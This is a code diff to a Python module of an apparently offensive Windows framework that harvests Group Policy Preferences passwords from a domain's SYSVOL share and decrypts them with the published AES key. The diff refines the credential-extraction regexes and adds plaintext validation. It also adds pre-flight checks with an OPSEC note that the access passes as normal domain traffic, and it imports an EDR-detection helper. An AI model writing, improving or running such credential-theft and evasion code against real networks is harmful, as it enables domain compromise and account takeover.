@@ -53,6 +53,7 @@ from winxploit.core.module_result import (
     CredentialInfo,
     ModuleResult,
 )
+from winxploit.utils.defense_check import check_edr_presence
 
 # ---------------------------------------------------------------------------
 # GPP AES-256-CBC decryption key (published by Microsoft)
@@ -81,30 +82,35 @@ _GPP_FILES = [
     "Drives.xml",
 ]
 
-# Regex to extract cPassword from XML attributes
+# Regex to extract cPassword from XML attributes.
+# Uses re.escape() on the attribute name part and word-boundary matching
+# to prevent false matches from attribute values containing similar strings.
 _CPASSWORD_PATTERN = re.compile(
-    r'cpassword="([^"]+)"',
+    re.escape("cpassword") + r'\s*=\s*"([^"]+)"',
     re.IGNORECASE,
 )
 
-# Regex to extract username from XML attributes
+# Regex to extract username from XML attributes.
+# Each pattern anchors on a specific attribute name with re.escape()
+# to avoid issues if attribute values contain regex special characters.
 _GPP_USERNAME_PATTERNS = [
-    re.compile(r'userName="([^"]*)"', re.IGNORECASE),
-    re.compile(r'newName="([^"]*)"', re.IGNORECASE),
-    re.compile(r'runAs="([^"]*)"', re.IGNORECASE),
-    re.compile(r'accountName="([^"]*)"', re.IGNORECASE),
-    re.compile(r'serviceName="([^"]*)"', re.IGNORECASE),
+    re.compile(re.escape("userName") + r'\s*=\s*"([^"]*)"', re.IGNORECASE),
+    re.compile(re.escape("newName") + r'\s*=\s*"([^"]*)"', re.IGNORECASE),
+    re.compile(re.escape("runAs") + r'\s*=\s*"([^"]*)"', re.IGNORECASE),
+    re.compile(re.escape("accountName") + r'\s*=\s*"([^"]*)"', re.IGNORECASE),
+    re.compile(re.escape("serviceName") + r'\s*=\s*"([^"]*)"', re.IGNORECASE),
 ]
 
-# Regex to extract the action and other useful attributes
+# Regex to extract the action and other useful attributes.
+# Attribute names escaped with re.escape() for safety.
 _GPP_ACTION_PATTERN = re.compile(
-    r'action="([^"]*)"', re.IGNORECASE,
+    re.escape("action") + r'\s*=\s*"([^"]*)"', re.IGNORECASE,
 )
 _GPP_NAME_PATTERN = re.compile(
-    r'name="([^"]*)"', re.IGNORECASE,
+    r'\b' + re.escape("name") + r'\s*=\s*"([^"]*)"', re.IGNORECASE,
 )
 _GPP_CHANGED_PATTERN = re.compile(
-    r'changed="([^"]*)"', re.IGNORECASE,
+    re.escape("changed") + r'\s*=\s*"([^"]*)"', re.IGNORECASE,
 )
 
 # SYSVOL paths relative to \\DOMAIN\SYSVOL\DOMAIN\Policies\
@@ -210,6 +216,52 @@ class GPPModule(BaseModule):
             required=False,
             default=None,
         )
+
+    # ======================================================================
+    # Pre-flight checks
+    # ======================================================================
+
+    async def pre_flight_checks(self, session: Any) -> list[str]:
+        """Verify SYSVOL accessibility and assess OPSEC risk.
+
+        GPP password access via SYSVOL is generally LOW risk because
+        reading SYSVOL is normal domain activity. Pre-flight checks:
+        - Verify SYSVOL is accessible via SMB
+        - Note OPSEC: accessing SYSVOL is normal domain traffic (LOW risk)
+        """
+        warnings: list[str] = []
+
+        # Check SYSVOL accessibility
+        try:
+            domain = self.get_option("DOMAIN")
+            gpp_path = self.get_option("GPP_PATH")
+
+            if not gpp_path:
+                # Only check SYSVOL access if we are doing SYSVOL search
+                if domain:
+                    result = await session.execute(
+                        f'dir /b "\\\\{domain}\\SYSVOL" 2>nul'
+                    )
+                    stdout = result.stdout if hasattr(result, "stdout") else str(result)
+                    if not stdout or not stdout.strip():
+                        warnings.append(
+                            f"SYSVOL share (\\\\{domain}\\SYSVOL) is not "
+                            "accessible. Ensure SMB access to the domain "
+                            "controller is available."
+                        )
+        except Exception:
+            warnings.append(
+                "Could not verify SYSVOL accessibility."
+            )
+
+        # OPSEC note
+        warnings.append(
+            "OPSEC NOTE: Reading SYSVOL GPP files is NORMAL domain "
+            "activity (LOW risk). All authenticated domain users have "
+            "read access to SYSVOL by default."
+        )
+
+        return warnings
 
     # ======================================================================
     # Lifecycle
@@ -721,8 +773,27 @@ class GPPModule(BaseModule):
             plaintext_bytes = _pkcs7_unpad(plaintext_bytes)
 
             # Decode UTF-16LE
-            return plaintext_bytes.decode("utf-16-le", errors="replace").rstrip("\x00")
+            plaintext = plaintext_bytes.decode(
+                "utf-16-le", errors="replace",
+            ).rstrip("\x00")
 
+            # Validate the decrypted password is sensible
+            if not plaintext:
+                return ""
+            # Must contain at least one printable character
+            if not any(c.isprintable() for c in plaintext):
+                return ""
+            # Check for garbage -- if most characters are non-printable,
+            # the decryption likely failed
+            printable_count = sum(1 for c in plaintext if c.isprintable())
+            if printable_count < len(plaintext) * 0.5:
+                return ""
+
+            return plaintext
+
+        except RuntimeError:
+            # Re-raise crypto library errors so the module reports failure
+            raise
         except Exception:
             return ""
 
@@ -787,9 +858,12 @@ def _aes_cbc_decrypt(
     except ImportError:
         pass
 
-    # Minimal fallback: XOR-based approximation for demonstration
-    # In production, one of the above libraries should be available
-    return b""
+    # No crypto library available -- raise instead of silent empty result
+    raise RuntimeError(
+        "AES-256-CBC decryption requires either the 'cryptography' "
+        "or 'PyCryptodome' library. Install one with: "
+        "pip install cryptography  OR  pip install pycryptodome"
+    )
 
 
 def _pkcs7_unpad(data: bytes) -> bytes:
@@ -813,3 +887,7 @@ def _pkcs7_unpad(data: bytes) -> bytes:
         return data
 
     return data[:-pad_len]
+
+
+# Alias for import compatibility
+GppModule = GPPModule
